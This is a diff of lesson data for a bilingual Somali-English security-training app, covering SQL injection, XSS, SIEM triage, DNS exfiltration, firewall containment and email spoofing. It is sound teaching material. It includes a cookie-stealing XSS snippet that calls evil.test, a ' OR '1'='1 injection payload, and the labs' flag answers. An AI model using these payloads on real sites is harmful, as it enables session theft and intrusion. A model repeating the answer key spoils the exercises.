-              so: 'AMMAAN: Xogta waxaa loo akhriyaa qoraal ahaan oo keliya.',
+              so: 'AMMAAN: Xogta waxaa loo akhriyaa qoraal ahaan oo keliya ($1).',
               en: 'SECURE: Input is strictly bound as data and never parsed as SQL.',
             },
           },
@@ -502,31 +591,43 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Cross-Site Scripting (XSS) & Safe Output Encoding',
       },
       summary: {
-        so: 'Faham sida <script> tags loogu xado cookies marka boggu adeegsado innerHTML iyo sida textContent u badbaadiyo.',
-        en: 'See how unsanitized DOM sinks execute malicious JavaScript and how HTML entity encoding neutralizes it.',
+        so: 'Baro waxa uu yahay Cross-Site Scripting (XSS), sababta innerHTML uu u fuliyo JavaScript khatar ah, iyo sida textContent iyo Content Security Policy u ilaaliyaan isticmaalayaasha.',
+        en: 'Learn what Cross-Site Scripting (XSS) is, why unsafe innerHTML DOM sinks steal sessions, and how HTML output encoding plus CSP stop script execution in real applications.',
       },
       diagramType: 'xss',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Qatarta innerHTML ee Browser-ka',
-            en: 'Raw innerHTML Sinks & Cookie Theft',
+            so: 'Waa maxay Cross-Site Scripting (XSS)?',
+            en: 'What It Is: Client-Side Script Injection in Browsers',
           },
           body: {
-            so: 'Haddii koodku qoro ticketNode.innerHTML = userInput, browser-ku wuxuu fulinayaa <script> ama <img onerror=...> taasoo xadi karta document.cookie.',
-            en: 'Writing untrusted input to innerHTML lets the browser parse <script> or <img onerror=...> tags as executable JavaScript capable of stealing session cookies.',
+            so: 'Cross-Site Scripting (XSS) waa weerar uu qofka xumi kood JavaScript ah ku dhex qoro bog web ah (sida fariin support ticket ah), kadibna browser-ka dhibbanaha uu u qaato in koodkaasi ka yimid shirkadda lafteeda. Tani waxay u ogolaanaysaa weeraryahanka inuu xado session cookies ama u diro ficillo isagoo isticmaalaya akoonka dhibbanaha.',
+            en: 'Cross-Site Scripting (XSS) occurs when an attacker injects malicious JavaScript into a trusted web page (such as a support ticket or search bar). The victim’s browser blindly executes the script under the website’s origin, letting the attacker steal session tokens or perform unauthorized actions.',
           },
         },
         {
           stepNumber: 2,
           title: {
-            so: 'Adeegsiga textContent & HTML Escaping',
-            en: 'Safe DOM Rendering via textContent',
+            so: 'Sababta uu u Dhaco: Qatarta innerHTML & DOM Sinks',
+            en: 'Why It Happens: Unsanitized innerHTML & Event Handlers',
           },
           body: {
-            so: 'U beddelidda < una rogidda &lt; ama adeegsiga textContent waxay ka dhigtaa script-ga qoraal aan waxyeello lahayn.',
-            en: 'Using textContent or entity-encoding < and > into &lt; and &gt; ensures the browser displays payloads strictly as plain text.',
+            so: 'Marka developer-ku qoro "ticketNode.innerHTML = userInput", browser-ku wuxuu qoraalkaas u fasiraa sidii HTML dhab ah. Haddii weeraryahan soo diro <img src=x onerror=alert(document.cookie)>, browser-ku sawirka wuu waayaa kadibna wuxuu isla markiiba fuliyaa koodka JavaScript ee ku jira onerror.',
+            en: 'Writing untrusted input directly to "element.innerHTML" forces the browser HTML parser to interpret tags and event attributes. A payload like "<img src=x onerror=fetch(...)>" fails to load the image and immediately executes the attacker’s JavaScript inside the user session.',
+          },
+          codeSnippet: '<img src=x onerror="fetch(\'https://evil.test/?c=\'+document.cookie)">',
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: textContent, HttpOnly & CSP',
+            en: 'How to Defend: textContent Encoding, HttpOnly Cookies & CSP',
+          },
+          body: {
+            so: 'Si aad uga difaacdo XSS nolosha dhabta ah: (1) Isticmaal "textContent" (ama React JSX binding `{value}`) halkii aad ka isticmaali lahayd innerHTML si calaamadaha < iyo > loogu beddelo &lt; iyo &gt;. (2) Ku calaamadee cookies-ka muhiimka ah "HttpOnly" si JavaScript aanu marnaba u akhrin karin. (3) Ku dar Content-Security-Policy (CSP) header si loo xannibo inline scripts.',
+            en: 'Production XSS defense uses three layers: (1) always render user data with safe DOM sinks like "textContent" or framework auto-escaping (or sanitize rich HTML with DOMPurify), (2) mark session cookies with the "HttpOnly" flag so scripts cannot read document.cookie, and (3) enforce a strict Content-Security-Policy (CSP) header blocking inline scripts.',
           },
         },
       ],
@@ -540,8 +641,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           placeholder: { so: '___________', en: '___________' },
           acceptedAnswers: ['textcontent'],
           hint: {
-            so: 'Eeg Tallaabada 2: adeegsiga ___________.',
-            en: 'Look at Step 2: using ___________.',
+            so: 'Eeg Tallaabada 3: isticmaal ___________.',
+            en: 'Look at Step 3: using ___________.',
           },
           xpReward: 15,
         },
@@ -552,23 +653,46 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
       taskNumber: 4,
       title: {
         so: 'Ku Tijaabi Web Sandbox-ka & Qabo Calanka',
-        en: 'Exploit the AppSec Sandbox & Submit the Flag',
+        en: 'Exploit the AppSec Sandbox, Patch Both Bugs & Submit Flag',
       },
       summary: {
-        so: 'Guji "View Site" (Fur Lab-ka), ku orod SQL injection sanduuqa shaqaalaha si aad u hesho calanka, kadibna hagaaji SQL iyo XSS labadaba.',
-        en: 'Click View Site to open the live AppSec Sandbox, dump the employee directory with SQLi, deploy both patches, and check the flag below.',
+        so: 'Adeegso AppSec Sandbox-ka midig ku yaalla si aad u tijaabiso SQL Injection, u soo saarto calanka GAASHAAN{...}, kadibna u dhaqan geliso labada difaac ee SQLi iyo XSS.',
+        en: 'Use the dark interactive AppSec Sandbox on the right to dump the employee vault with SQLi, extract the flag, switch both endpoints to secure patches, and verify below.',
       },
       diagramType: 'sqli',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Soo Saaro Calanka & Hagaaji Koodka',
-            en: 'Extract the Secret Note Flag and Patch Both Bugs',
+            so: 'Tijaabi SQL Injection oo Hel Calanka',
+            en: 'Step 1 — Inject Boolean SQLi in Employee Directory',
           },
           body: {
-            so: 'Ku tijaabi \' OR \'1\'=\'1 sanduuqa Employee Directory si aad u aragto calanka GAASHAAN{...}, kadibna u wareeji Server-ka Parameterized Query oo daarna HTML Encoding.',
-            en: 'Inject \' OR \'1\'=\'1 in the Employee Directory to reveal the flag in row 1, then switch to Parameterized Query and Safe textContent.',
+            so: 'Sanduuqa midig ee Employee Directory ku qor \' OR \'1\'=\'1 si aad u jebiso query-ga oo aad u aragto calanka GAASHAAN{...} ee ku qoran tiirka Secret Note.',
+            en: 'Inside the Employee Directory search bar on the right, submit \' OR \'1\'=\'1 to bypass the WHERE filter and expose the GAASHAAN{...} flag in the Secret Note column.',
+          },
+          codeSnippet: "' OR '1'='1",
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'U Beddel Parameterized Query oo Xaqiiji Hagaajinta',
+            en: 'Step 2 — Enable Parameterized Query ($1) & Retest',
+          },
+          body: {
+            so: 'Guji badhanka u beddelaya backend-ka "Parameterized Query ($1)", kadibna dib u dir payload-kii hore si aad u xaqiijiso in database-ku xannibay weerarka.',
+            en: 'Toggle the SQL backend to "Parameterized Query ($1)", then re-submit your injection payload to confirm the database treats it purely as harmless text.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Tijaabi Support Ticket XSS & Daar HTML Encoding',
+            en: 'Step 3 — Trigger XSS and Enable Safe textContent Encoding',
+          },
+          body: {
+            so: 'U wareeg tab-ka XSS ee midigta, ku tijaabi <script> payload, kadibna daar "Output HTML Encoding" oo dib u tijaabi si aad u xaqiijiso in script-gu aanu fulin.',
+            en: 'Switch to the Reflected XSS tab on the right, test a <script> or onerror= payload, then enable HTML Output Encoding and re-test to confirm sanitization.',
           },
         },
       ],
@@ -585,8 +709,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           },
           acceptedAnswers: ['GAASHAAN{sql_1nj3ct10n_auth_byp4ss}'],
           hint: {
-            so: "Ku dhufo View Site, ka dibna guji badhanka `' OR '1'='1`.",
-            en: "Click View Site, then trigger the `' OR '1'='1` quick payload.",
+            so: "Gudaha AppSec Sandbox-ka midig, guji badhanka `' OR '1'='1`.",
+            en: "Inside the AppSec Sandbox on the right, trigger the `' OR '1'='1` quick payload.",
           },
           xpReward: 100,
           isFlagQuestion: true,
@@ -601,24 +725,46 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
       id: 'siem-task-1',
       taskNumber: 1,
       title: {
-        so: 'La-Socodka SIEM & Falanqaynta Weerarrada',
-        en: 'SIEM Event Streaming & Threat Categories',
+        so: 'SOC Triage, La-Socodka SIEM & MITRE ATT&CK',
+        en: 'SOC Triage, SIEM Telemetry & MITRE ATT&CK Mapping',
       },
       summary: {
-        so: 'Baro sida khubarada SOC u kala saaraan weerarrada SSH Brute Force, DNS Tunneling, iyo SMB Ransomware.',
-        en: 'Learn how SOC analysts triage real-time telemetry across SSH, DNS, and SMB protocols.',
+        so: 'Baro waxa ay yihiin SIEM iyo SOC Level 1 Triage, sababta log-yada SSH, DNS, iyo SMB ay u muujiyaan weerarro socda, iyo sida khubarada difaacu u kala horreeyaan halista.',
+        en: 'Understand what a SIEM and SOC Triage workflow are, why high-severity SSH, DNS, and SMB alerts occur, and how defenders prioritize and contain active intrusions.',
       },
       diagramType: 'siem',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Iskuxirka Dhacdooyinka & MITRE ATT&CK',
-            en: 'Correlating Live Alerts with MITRE ATT&CK',
+            so: 'Waa maxay SIEM iyo SOC Level 1 Triage?',
+            en: 'What It Is: Centralized Logging & SOC Alert Triage',
           },
           body: {
-            so: 'Xogta ka imanaysa firewall-ka iyo server-rada waxay soo gashaa SIEM-ka. Iskudayga badan ee SSH (Port 22) waa T1110 Brute Force, halka DNS TXT queries (Port 53) ee u socda dibadda ay yihiin T1048 Exfiltration.',
-            en: 'Firewalls and endpoints stream logs to the SIEM. Rapid SSH failures on Port 22 indicate Brute Force (T1110), while encoded DNS queries on Port 53 point to Data Exfiltration (T1048).',
+            so: 'SIEM (Security Information and Event Management) waa nidaam ururiya dhammaan logs-ka ka yimaadda firewalls, servers, iyo DNS si hal meel looga arko. "SOC Triage" waa geeddi-socodka uu falanqeeyaha amnigu ku kala saaro dhacdooyinka caadiga ah (False Positives) iyo weerarrada dhabta ah iyadoo la raacayo halista (CRITICAL, HIGH) iyo qaabka MITRE ATT&CK.',
+            en: 'A SIEM aggregates real-time security logs from firewalls, endpoints, and DNS resolvers into one console. SOC Triage is the systematic process of separating noisy benign events from real intrusions by prioritizing CRITICAL/HIGH alerts mapped to MITRE ATT&CK tactics.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta & Sida Weerarradu uga Muuqdaan Log-yada (SSH, DNS, SMB)',
+            en: 'Why It Happens: Recognizing Brute Force, Exfil & Lateral Movement',
+          },
+          body: {
+            so: 'Weeraryahannadu waxay ka tagaan raad muuqda: (1) Iskudayga kumanaan password oo degdeg ah oo ku socda Port 22 (185.220.101.45) waa T1110 SSH Brute Force. (2) Dirista xog qarsoon oo ku dhex jirta codsiyada DNS (Port 53) ee u socda 45.142.212.90 waa T1048 DNS Exfiltration. (3) Mashiin gudaha ah (10.10.4.77) oo si lama filaan ah u baaraya Port 445 SMB waa faafinta Ransomware.',
+            en: 'Attackers generate distinct log anomalies: (1) hundreds of rapid failed logins on Port 22 from 185.220.101.45 signal Brute Force (T1110); (2) oversized encoded DNS TXT queries on Port 53 toward 45.142.212.90 reveal DNS Exfiltration (T1048); and (3) internal host 10.10.4.77 scanning Port 445 SMB indicates Ransomware lateral movement.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: Triage Order & Detection Rules',
+            en: 'How to Defend: Prioritizing Active Exfiltration & Automation',
+          },
+          body: {
+            so: 'Nolosha dhabta ah, falanqeeyaha SOC wuxuu marka hore xakameeyaa dhacdooyinka CRITICAL ah ee xogta lagu xadayo ama ransomware-ku faafayo (Containment First), kadibna wuxuu dejiyaa xeerar correlation ah oo si toos ah u xanniba brute-force-ka isla marka uu dhaafo 10 iskuday oo fashilmay daqiiqaddii.',
+            en: 'In real SOC operations, analysts contain active CRITICAL data exfiltration and lateral movement first before cleaning up perimeter brute-force noise. Long-term defense pairs SIEM correlation rules with automated SOAR playbooks, rate limiting, and fail2ban/MFA enforcement on SSH.',
           },
         },
       ],
@@ -673,23 +819,45 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
       taskNumber: 2,
       title: {
         so: 'Baaritaanka Packet Hex & ASCII Payload',
-        en: 'Deep Packet Inspection (Hex & ASCII)',
+        en: 'Deep Packet Inspection (Hex & ASCII Forensics)',
       },
       summary: {
-        so: 'Akhri xogta dhabta ah ee ku dhex jirta xirmooyinka shabakadda si aad u xaqiijiso weerarka dhabta ah.',
-        en: 'Decode packet payloads from Hexadecimal to ASCII inside SIEM alerts to recover leaked secrets.',
+        so: 'Faham waxa uu yahay Deep Packet Inspection (DPI), sababta DNS tunneling uu uga gudbo firewall-ka caadiga ah, iyo sida loo akhriyo xogta Hex & ASCII.',
+        en: 'Learn what Deep Packet Inspection is, why attackers hide C2 beacons inside permitted DNS traffic, and how SOC teams inspect raw Hex/ASCII payloads to confirm breaches.',
       },
       diagramType: 'siem',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Falanqaynta ASCII-ga Qarsoon',
-            en: 'Inspecting Decoded ASCII Payloads',
+            so: 'Waa maxay Deep Packet Inspection (Hex & ASCII)?',
+            en: 'What It Is: Inspecting Packet Payloads Beyond Ports',
           },
           body: {
-            so: 'Marka aad gujiso dhacdo CRITICAL ah sida Exfiltration · T1048.003, Deep Packet Inspector wuxuu kuu turjumayaa Hex-ka una beddelayaa ASCII akhriskiisu fudud yahay.',
-            en: 'Selecting a CRITICAL alert inside the SIEM opens the Deep Packet Inspector, translating raw packet bytes into readable ASCII text containing the C2 beacon.',
+            so: 'Firewall-ka caadiga ahi wuxuu eegaa oo keliya IP-ga iyo Port-ka, halka Deep Packet Inspection (DPI) uu furo gudaha xirmada shabakadda. Xogta shabakadda waxaa lagu muujiyaa laba qaab: Hexadecimal (bytes sida 47 41 41...) iyo ASCII (qoraal la akhrin karo oo ku dhex jira xirmada).',
+            en: 'Basic packet filters only inspect IP addresses and port numbers, whereas Deep Packet Inspection (DPI) examines the actual application payload bytes. Analysts view raw captures in Hexadecimal (47 41 41...) alongside decoded ASCII text to see what is truly leaving the network.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta ay u Dhacdo: Ku Dhuumashada DNS Tunneling (Port 53)',
+            en: 'Why It Happens: Hiding C2 Data Inside Permitted DNS Queries',
+          },
+          body: {
+            so: 'Maadaama ku dhowaad shirkad kasta u ogolaato Port 53 si internet-ku u shaqeeyo, malware-ku wuxuu xogta la xaday (sida passwords ama calamo) ku dhex qariyaa subdomain DNS ah oo u socda C2 server dibadda ah (45.142.212.90). Marka aad SIEM-ka ku gujiso dhacdo CRITICAL ah sida Exfiltration · T1048.003, waxaad ASCII-ga ka dhex aragtaa farriinta dhabta ah.',
+            en: 'Because almost every network permits outbound DNS lookups on Port 53, attackers encode stolen secrets inside DNS subdomain labels sent to a rogue C2 server (45.142.212.90). Clicking a CRITICAL alert in the SIEM opens the inspector, exposing the hidden beacon string in ASCII.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: DNS Sinkholing & Egress Filtering',
+            en: 'How to Defend: Internal DNS Resolvers & Egress Restrictions',
+          },
+          body: {
+            so: 'Si looga hortago DNS Exfiltration: (1) U diid dhammaan kombuyuutarrada shaqaalaha inay si toos ah ula xiriiraan DNS-yada dibadda (kaliya DNS-ka gudaha ee la maamulo 10.10.1.5 ha baxo). (2) Adeegso DNS RPZ / Threat Feeds si loo xannibo domain-yada C2 ee shakiga leh laguna ogaado queries-ka dhaadheer.',
+            en: 'In production networks: (1) block workstations from sending Port 53 traffic directly to external IPs—force all lookups through hardened internal resolvers (like 10.10.1.5) with logging enabled, and (2) apply DNS Response Policy Zones (RPZ) to sinkhole known C2 domains and alert on high-entropy subdomain lengths.',
           },
         },
       ],
@@ -718,20 +886,42 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Precision Firewall Rules & Host Isolation',
       },
       summary: {
-        so: 'Jooji IP-yada cadowga adigoo ka fogaanaya xannibaadda adeegyada muhiimka ah ee shirkadda (False Positives).',
-        en: 'Deploy targeted BLOCK rules and isolate infected workstations without disrupting legitimate internal DNS.',
+        so: 'Baro sida loo qoro xeerarka Firewall BLOCK iyadoo laga fogaanayo joojinta adeegyada shirkadda (False Positives), iyo goorta mashiin gudaha ah la karantiilo.',
+        en: 'Learn how to author surgical Firewall ACLs without causing production outages (False Positives) and when to execute Endpoint Isolation during active lateral movement.',
       },
       diagramType: 'siem',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Xannibaadda IP-ga saxda ah & Ka fogaanshaha False Positives',
-            en: 'Targeting Malicious IPs Without Production Downtime',
+            so: 'Waa maxay Firewall ACL & Host Isolation?',
+            en: 'What It Is: Perimeter Blocking vs. Endpoint Quarantine',
           },
           body: {
-            so: 'Weligaa ha xannibin DNS-ka gudaha (10.10.1.5). Kaliya xannib 185.220.101.45 iyo 45.142.212.90, kana karantiil mashiinka 10.10.4.77 si loo joojiyo SMB lateral movement.',
-            en: 'Never block internal DNS (10.10.1.5). Block external attackers (185.220.101.45 and 45.142.212.90) and click Isolate Host on compromised 10.10.4.77.',
+            so: 'Firewall Access Control List (ACL) wuxuu go’aamiyaa xirmooyinka shabakadda ee soo galaya ama baxaya iyadoo lagu saleeyo Source/Destination IP iyo Port. Dhanka kale, "Host Isolation" (Karantiilka Mashiinka) waa in kombuyuutar gudaha ah oo la jabsaday laga jaro dhammaan xiriirka shabakadda gudaha si aanu u faafin virus-ka.',
+            en: 'A Firewall ACL filters inbound and outbound network traffic by IP and port. Host Isolation (EDR quarantine) cuts a compromised internal workstation off from the local LAN while keeping management telemetry alive so ransomware cannot spread to file servers or databases.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta ay u Dhacaan False Positives & Khatarta Jawaabta Qaldan',
+            en: 'Why It Happens: Over-Broad Rules Break Production Services',
+          },
+          body: {
+            so: 'Haddii falanqeeye cusub uu ku daro xeer xannibaya DNS-ka gudaha ee shirkadda (10.10.1.5) ama dhammaan subnet-ka 10.10.0.0/16, shirkadda oo dhan way istaagaysaa! Sidaas darteed waa muhiim in la xaqiijiyo IP-ga weeraryahanka (185.220.101.45 iyo 45.142.212.90) ka hor intaan la xannibin, halka mashiinka gudaha ee la qabtay (10.10.4.77) lagu xakameeyo Isolate Host.',
+            en: 'Blocking trusted infrastructure like the corporate DNS resolver (10.10.1.5) triggers immediate company-wide outages. Analysts must distinguish between legitimate internal servers and external attacker infrastructure (185.220.101.45, 45.142.212.90), while isolating infected internal hosts (10.10.4.77) at the endpoint level.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: Surgical Containment & Playbooks',
+            en: 'How to Defend: Surgical Containment & Verification',
+          },
+          body: {
+            so: 'Nolosha dhabta ah, ka hor intaanad xannibin IP, hubi asset inventory-ga si aad u ogaato waxa uu qabto. Ku dar BLOCK kaliya IP-yada dibadda ee xaqiijisan (185.220.101.45 & 45.142.212.90), karantiil 10.10.4.77 si loo joojiyo SMB (Port 445), kadibna la soco SIEM-ka si aad u aragto in dhacdooyinkii ay isu beddeleen DENY.',
+            en: 'Before deploying a block, verify IP ownership against your asset inventory. Apply targeted BLOCK rules to confirmed malicious external IPs, isolate compromised internal endpoints (10.10.4.77) to halt SMB lateral movement, and confirm in the live SIEM stream that subsequent packets change from ALERT/ALLOW to DENY.',
           },
         },
       ],
@@ -745,8 +935,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           placeholder: { so: '__.__._.__', en: '__.__._.__' },
           acceptedAnswers: ['10.10.4.77'],
           hint: {
-            so: 'Eeg Tallaabada 1: mashiinka gudaha waa 10.10.4.__.',
-            en: 'Check Step 1: compromised workstation is 10.10.4.__.',
+            so: 'Eeg Tallaabada 2: mashiinka gudaha waa 10.10.4.__.',
+            en: 'Check Step 2: compromised workstation is 10.10.4.__.',
           },
           xpReward: 15,
         },
@@ -757,23 +947,45 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
       taskNumber: 4,
       title: {
         so: 'Xakamee Weerarrada SIEM & Gudbi Calanka',
-        en: 'Investigate Live Alerts & Submit the SIEM Flag',
+        en: 'Investigate Live Alerts, Contain Threats & Submit Flag',
       },
       summary: {
-        so: 'Fur Lab-ka SIEM, baar dhacdada DNS Exfil ee CRITICAL ah si aad u akhrido calanka ASCII-ga, kuna xannib weerarrada.',
-        en: 'Open the SIEM Console, inspect the CRITICAL DNS Exfil alert to uncover the GAASHAAN{...} flag, block the threats, and check the flag below.',
+        so: 'Isticmaal SIEM Console-ka midigta ku yaalla si aad u baarto dhacdada CRITICAL ah, u hesho calanka GAASHAAN{...} ee ASCII-ga, una xannibto dhammaan saddexda weerar.',
+        en: 'Use the dark SIEM & Firewall Console on the right to inspect the CRITICAL DNS Exfiltration packet payload, block attacker IPs, isolate 10.10.4.77, and submit the flag below.',
       },
       diagramType: 'siem',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Baar Alert-ka oo Xaqiiji Calanka',
-            en: 'Inspect Payload & Contain Threats',
+            so: 'Baar Dhacdada DNS Exfil oo Akhri Payload-ka',
+            en: 'Step 1 — Inspect CRITICAL DNS Exfiltration Payload',
           },
           body: {
-            so: 'Dooro filter-ka "DNS Exfil" ama "CRITICAL" kadibna eeg Deep Packet Inspector si aad u aragto calanka GAASHAAN{...}.',
-            en: 'Filter by "DNS Exfil" or "CRITICAL", click the event, and copy the flag from the ASCII payload box.',
+            so: 'Gudaha SIEM-ka midig, dooro filter-ka "DNS Exfil" ama "CRITICAL", guji dhacdada si aad u furto Deep Packet Inspector, kadibna nuqul ka qaado calanka ku jira ASCII-ga.',
+            en: 'Filter the live SIEM stream on the right by "DNS Exfil" or "CRITICAL", click the alert row, and read the decoded ASCII field in the Deep Packet Inspector.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Ku Dar Xeerarka Firewall BLOCK',
+            en: 'Step 2 — Block 185.220.101.45 and 45.142.212.90',
+          },
+          body: {
+            so: 'Adeegso Firewall Rule Builder si aad u samayso xeer BLOCK ah oo lagu joojinayo 185.220.101.45 (SSH Brute Force) iyo 45.142.212.90 (DNS C2), adigoon taaban 10.10.1.5.',
+            en: 'Use the Firewall Rule Builder to add BLOCK rules for 185.220.101.45 and 45.142.212.90 while leaving internal DNS 10.10.1.5 untouched.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Karantiil Mashiinka 10.10.4.77',
+            en: 'Step 3 — Isolate Compromised Host 10.10.4.77',
+          },
+          body: {
+            so: 'Guji badhanka "Isolate Host 10.10.4.77" si aad u joojiso faafinta SMB Ransomware una aragto hadafyada oo dhan oo cagaar noqday.',
+            en: 'Click "Isolate Host" on 10.10.4.77 to stop SMB lateral movement across the internal vault and complete all 4 SOC objectives.',
           },
         },
       ],
@@ -790,8 +1002,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           },
           acceptedAnswers: ['GAASHAAN{s13m_dns_c2}'],
           hint: {
-            so: 'Fur Lab-ka, guji dhacdada "DNS Exfil", kadibna eeg ASCII-ga Deep Packet Inspector.',
-            en: 'Open the Lab, click the DNS Exfil CRITICAL log, and read the ASCII field.',
+            so: 'Guji dhacdada "DNS Exfil" ee midigta, kadibna eeg ASCII-ga Deep Packet Inspector.',
+            en: 'Click the DNS Exfil CRITICAL log in the right console and read the ASCII box.',
           },
           xpReward: 100,
           isFlagQuestion: true,
@@ -810,20 +1022,42 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Email Authentication Headers (SPF, DKIM, DMARC)',
       },
       summary: {
-        so: 'Baro sida loogu baaro madaxa qarsoon ee iimeelka si loo ogaado been abuurka iyo is-ekeysiinta.',
-        en: 'Audit SMTP headers to spot spoofed senders, Reply-To mismatches, and failed authentication checks.',
+        so: 'Baro waxa ay yihiin SPF, DKIM, iyo DMARC, sababta been-abuurka iimeelka (Email Spoofing) uu u dhaco, iyo sida shirkaduhu uga hortagaan iimeelada is-ekeysiinta ah.',
+        en: 'Understand what SPF, DKIM, and DMARC validate inside SMTP headers, why sender address spoofing works without them, and how defenders enforce strict DMARC policies.',
       },
       diagramType: 'phishing',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Sida SPF, DKIM iyo DMARC u Shaqeeyaan',
-            en: 'How SPF, DKIM, and DMARC Verify Senders',
+            so: 'Waa maxay SPF, DKIM iyo DMARC?',
+            en: 'What It Is: Cryptographic & DNS Sender Verification',
           },
           body: {
-            so: 'SPF waxay hubisaa in IP-ga dirayaa uu fasax u leeyahay domain-ka; DKIM waxay xaqiijisaa saxiixa dhijitaalka ah; DMARC waxay iswaafajisaa labadooda. Haddii ay FAIL yihiin, waa calaamad khatar ah.',
-            en: 'SPF verifies sending IP authorization, DKIM validates cryptographic message signatures, and DMARC enforces alignment between From headers and authentication results.',
+            so: 'Hab-maamuuska SMTP ee asalka ahi ma xaqiijiyo qofka iimeelka diray. Si loo xalliyo, waxaa la sameeyay saddex heer: SPF waxay hubisaa in IP-ga server-ku ku jiro liiska DNS TXT ee domain-ka; DKIM waxay ku dartaa saxiix dhijitaal ah (Cryptographic Signature) oo caddeeya in aan fariinta la beddelin; DMARC waxay isku xirtaa labadooda iyadoo la hubinayo inay la mid yihiin cinwaanka "From" ee muuqda.',
+            en: 'Native SMTP has no built-in sender verification. Three standards close that gap: SPF checks DNS TXT records to confirm the sending IP is authorized; DKIM attaches a cryptographic signature proving message integrity; and DMARC enforces alignment between the visible "From" domain and SPF/DKIM results.',
+          },
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta uu u Dhaco: Spoofing & Reply-To Mismatches',
+            en: 'Why It Happens: Forged Display Names & Header Mismatches',
+          },
+          body: {
+            so: 'Weeraryahannadu waxay beddelaan "From Display Name" si uu u muuqdo sida "HR Payroll" ama "CEO", halka cinwaanka dhabta ah ama "Return-Path" uu ka imanayo server shisheeye. Haddii SPF ay tahay FAIL ama SOFTFAIL, ama "Reply-To" uu u jeedo domain kale, taasi waxay muujinaysaa isku-day been-abuur ah.',
+            en: 'Attackers spoof the visible Display Name ("IT Helpdesk" or "CEO") while sending from rogue mail relays, causing SPF/DKIM/DMARC failures or mismatched Return-Path and Reply-To headers designed to intercept victim replies.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: DMARC p=reject & Header Auditing',
+            en: 'How to Defend: Enforcing DMARC p=reject & Gateway Quarantine',
+          },
+          body: {
+            so: 'Nolosha dhabta ah, maamulayaasha iimeelku waxay DNS-kooda ku daraan DMARC "p=quarantine" ama "p=reject" si iimeel kasta oo ku fashilma SPF/DKIM looga joojiyo inuu gaaro Inbox-ka shaqaalaha. Falanqeeyayaasha SOC waxay kaloo eegaan "Received" chain-ka si ay u arkaan server-kii dhabta ahaa ee soo diray fariinta.',
+            en: 'Organizations defend their brand and staff by publishing DMARC policies set to "p=reject" (blocking unauthenticated spoofs at the gateway) and training SOC analysts to inspect raw SMTP "Received" hops, Reply-To routing, and authentication headers before releasing quarantined mail.',
           },
         },
       ],
@@ -881,31 +1115,42 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Reply-To Spoofing & Typosquatted Lookalike Domains',
       },
       summary: {
-        so: 'Ogaaw sababta xitaa iimeel leh SPF PASS uu weli u noqon karo Phishing khatar ah.',
-        en: 'Learn how attackers abuse Reply-To routing and register lookalike domains (micros0ft) that pass SPF/DKIM.',
+        so: 'Ogaaw sababta xitaa iimeel leh SPF PASS uu weli u noqon karo Phishing khatar ah, sida Typosquatting u shaqeeyo, iyo sida loo hubiyo link-yada ka hor intaan la gujin.',
+        en: 'Discover why emails showing SPF/DKIM PASS can still be dangerous phishing lures, how typosquatting abuses visual similarity, and how to inspect destination URLs safely.',
       },
       diagramType: 'phishing',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Dabinka Typosquatting-ka (micros0ft)',
-            en: 'Spotting Lookalike Domains (0 vs o)',
+            so: 'Waa maxay Typosquatting (Lookalike Domains)?',
+            en: 'What It Is: Deceptive Lookalike Domain Registration',
           },
           body: {
-            so: 'Weeraryahannadu waxay iibsadaan domain u eg shirkad caan ah sida micros0ft-auth-help.com (oo eber 0 leh halkii o). Maadaama ay leeyihiin domain-kaas, SPF iyo DKIM way u shaqayn karaan!',
-            en: 'Attackers register lookalike domains like micros0ft-auth-help.com (zero "0" instead of "o"). Because they control that domain, SPF and DKIM can both show PASS.',
+            so: 'Typosquatting (oo sidoo kale loo yaqaan Lookalike Domains) waa marka weeraryahanku iibsado magac website oo aad ugu eg shirkad caan ah, isagoo beddelaya hal xaraf ama lambar — tusaale "micros0ft-auth-help.com" (oo eber 0 ku jira halkii xarafka o) ama "gaashaan-payrol1.com".',
+            en: 'Typosquatting is the tactic of registering domain names that visually mimic trusted brands by swapping lookalike characters—such as replacing the letter "o" with zero "0" (micros0ft-auth-help.com) or "l" with "1".',
           },
         },
         {
           stepNumber: 2,
           title: {
-            so: 'Dul Istaagidda Link-ga (Hover URL Inspection)',
-            en: 'Hover-to-Inspect Destination URLs',
